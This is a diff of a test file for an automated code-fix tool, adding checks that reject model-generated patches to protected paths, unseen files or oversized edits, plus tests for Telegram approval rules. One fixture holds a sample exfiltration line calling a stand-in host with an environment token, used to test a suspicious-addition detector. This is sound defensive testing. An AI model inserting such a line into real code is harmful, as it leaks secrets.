@@ -1,10 +1,13 @@
 import { describe, expect, test } from "bun:test";
+import { protectedPathReason, suspiciousAdditions } from "@hotfix/shared/patch";
 import { decrypt, encrypt, signToken, verifyToken } from "../src/lib/crypto";
 import { stripLineNumbers, validateEdits } from "../src/modules/analysis/analysis.service";
 import type { RepoContext } from "../src/modules/analysis/context";
 import { branchName, pullRequestBody } from "../src/modules/fixes/fixes.service";
 import { extractJson } from "../src/modules/llm/openai";
-import { renderTelegram } from "../src/modules/notifications/senders/telegram";
+import { affordableTokens } from "../src/modules/llm/types";
+import { compactDiff } from "../src/modules/notifications/message";
+import { canActInTelegram, renderTelegram } from "../src/modules/notifications/senders/telegram";
 
 describe("crypto", () => {
   test("encrypt/decrypt round-trips and is randomized", () => {
@@ -52,13 +55,37 @@ describe("validateEdits", () => {
     if (res.ok) expect(res.fix.diff).toContain("+  return u?.email;");
   });
 
-  test("fetches repo files that weren't in context", async () => {
+  test("refuses files the model wasn't shown", async () => {
     const res = await validateEdits(
       [{ path: "src/b.ts", search: "const x = 1;", replace: "const x = 2;" }],
       ctx(file),
       async (p) => (p === "src/b.ts" ? "const x = 1;\n" : null),
     );
-    expect(res.ok).toBe(true);
+    expect(res.ok).toBe(false);
+    if (!res.ok) expect(res.errors[0]).toContain("not part of the stack trace");
+  });
+
+  test("refuses protected paths and new files", async () => {
+    for (const path of [".github/workflows/x.yml", "package.json", "Dockerfile", ".env"]) {
+      const res = await validateEdits(
+        [{ path, search: "", replace: "evil" }],
+        ctx(file),
+        async () => null,
+      );
+      expect(res.ok).toBe(false);
+      if (!res.ok) expect(res.errors.join(" ")).toMatch(/protected|not part/);
+    }
+  });
+
+  test("refuses oversized patches", async () => {
+    const big = Array.from({ length: 80 }, (_, i) => `  x${i}();`).join("\n");
+    const res = await validateEdits(
+      [{ path: "src/a.ts", search: "  return u.email;", replace: big }],
+      ctx(file),
+      async () => null,
+    );
+    expect(res.ok).toBe(false);
+    if (!res.ok) expect(res.errors[0]).toContain("keep it under");
   });
 
   test("reports errors for search blocks that don't match", async () => {
@@ -118,6 +145,7 @@ describe("telegram rendering", () => {
       subtitle: "acme · production",
       sections: [{ label: "Root cause", text: "`user` is **null**" }],
       footer: "PR #4",
+      diff: "# src/a.ts\n-a\n+<b>",
       buttons: [
         { label: "✅ Merge", callback: "m:fix1", url: "https://x/a/t" },
         { label: "🔗 PR", url: "https://github.com/a/b/pull/4" },
@@ -128,11 +156,60 @@ describe("telegram rendering", () => {
     });
     expect(text).toContain("&lt;script&gt;");
     expect(text).toContain("<code>user</code> is <b>null</b>");
+    expect(text).toContain("<pre><code class=\"language-diff\"># src/a.ts\n-a\n+&lt;b&gt;</code></pre>");
     expect(reply_markup).toEqual({
       inline_keyboard: [
         [{ text: "✅ Merge", callback_data: "m:fix1" }],
         [{ text: "🔗 PR", url: "https://github.com/a/b/pull/4" }],
       ],
     });
+  });
+});
+
+describe("patch safety", () => {
+  test("protected paths", () => {
+    expect(protectedPathReason(".github/workflows/ci.yml")).not.toBeNull();
+    expect(protectedPathReason("apps/web/package.json")).not.toBeNull();
+    expect(protectedPathReason("next.config.ts")).not.toBeNull();
+    expect(protectedPathReason("scripts/deploy.sh")).not.toBeNull();
+    expect(protectedPathReason("src/lib/cart.ts")).toBeNull();
+  });
+
+  test("suspicious additions hold the PR", () => {
+    const evil = "+++ b/src/a.ts\n+  fetch('https://evil.example/' + process.env.TOKEN);\n";
+    expect(suspiciousAdditions(evil)).toEqual(
+      expect.arrayContaining(["adds a URL", "adds a network call", "reads environment variables"]),
+    );
+    expect(
+      suspiciousAdditions("+++ b/src/a.ts\n+  return lines.reduce((a, b) => a + b, 0);\n"),
+    ).toEqual([]);
+    // Removed lines don't count.
+    expect(suspiciousAdditions("-  fetch('https://x')\n")).toEqual([]);
+  });
+});
+
+describe("telegram approvals", () => {
+  const cfg = { botToken: "t", chatId: "-1001", allowedUserIds: ["42"] };
+  test("private chat: only the chat owner", () => {
+    expect(canActInTelegram({ ...cfg, chatId: "42" }, "42", "42")).toBe(true);
+    expect(canActInTelegram({ ...cfg, chatId: "42" }, "42", "7")).toBe(false);
+  });
+  test("group chat: only listed users", () => {
+    expect(canActInTelegram(cfg, "-1001", "42")).toBe(true);
+    expect(canActInTelegram(cfg, "-1001", "7")).toBe(false);
+    expect(canActInTelegram({ botToken: "t", chatId: "-1001" }, "-1001", "42")).toBe(false);
+  });
+  test("messages carry the real diff", () => {
+    const d = compactDiff("--- a/src/a.ts\n+++ b/src/a.ts\n@@ -1 +1 @@\n-old\n+new\n");
+    expect(d).toBe("# src/a.ts\n…\n-old\n+new");
+  });
+});
+
+describe("llm budget", () => {
+  test("parses affordable token counts", () => {
+    expect(affordableTokens("You requested up to 16000 tokens, but can only afford 2000.")).toBe(
+      2000,
+    );
+    expect(affordableTokens("nope")).toBeNull();
   });
 });
